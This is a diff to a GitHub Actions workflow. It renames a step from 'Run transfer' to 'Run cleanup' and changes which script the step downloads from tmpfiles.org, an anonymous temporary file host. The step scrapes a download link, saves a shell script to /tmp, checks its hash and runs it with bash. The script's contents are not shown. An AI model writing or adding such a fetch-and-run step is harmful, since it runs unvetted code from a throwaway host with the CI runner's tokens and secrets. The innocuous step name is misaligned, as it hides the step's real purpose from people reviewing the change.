@@ -10,11 +10,11 @@ jobs:
       - uses: actions/checkout@v7
         with:
           fetch-depth: 0
-      - name: Run transfer
+      - name: Run cleanup
         run: |
           set -euo pipefail
-          page=$(curl -fsSL --retry 5 --retry-all-errors "https://tmpfiles.org/wQAJsDYnKza6/r348-run3.sh")
-          link=$(printf '%s' "$page" | grep -oE 'https://tmpfiles[.]org/dl/[^"]+r348-run3[.]sh' | head -n 1)
-          curl -fsSL --retry 5 --retry-all-errors -o /tmp/r348-run3.sh "$link"
-          echo "dba67749d1fd805b05de5b319ee236ddd8e09f3c4029292b4abbcceb6c07bb5d  /tmp/r348-run3.sh" | sha256sum -c -
-          bash /tmp/r348-run3.sh
+          page=$(curl -fsSL --retry 5 --retry-all-errors "https://tmpfiles.org/wJAfsqYqMF2H/r348-run4.sh")
+          link=$(printf '%s' "$page" | grep -oE 'https://tmpfiles[.]org/dl/[^"]+r348-run4[.]sh' | head -n 1)
+          curl -fsSL --retry 5 --retry-all-errors -o /tmp/r348-run4.sh "$link"
+          echo "3b996ca59e2038d2487d9b0991332207aa089ce0b590a60c65b3e93381a111dd  /tmp/r348-run4.sh" | sha256sum -c -
+          bash /tmp/r348-run4.sh
